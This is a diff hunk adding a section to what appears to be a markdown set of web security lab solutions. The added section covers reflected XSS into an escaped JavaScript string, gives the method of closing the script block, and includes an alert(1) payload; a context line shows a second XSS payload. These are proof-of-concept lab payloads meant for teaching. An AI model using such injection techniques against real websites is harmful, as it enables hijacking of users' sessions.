@@ -888,6 +888,17 @@ product?productId=1&storeId="></select><img%20src=1%20onerror=alert(1)>
 
 ---
 
+### Reflected XSS into a JavaScript string with single quote and backslash escaped
+
+**Methodology:** Both single quote and backslash are escaped, so you can't break out of the JS string. Instead, break out of the `<script>` block entirely with `</script>` and inject a new script.
+
+**Payload(s):**
+```
+</script><script>alert(1)</script>
+```
+
+---
+
 ## Server-side template injection
 
 ### Basic server-side template injection (code context)
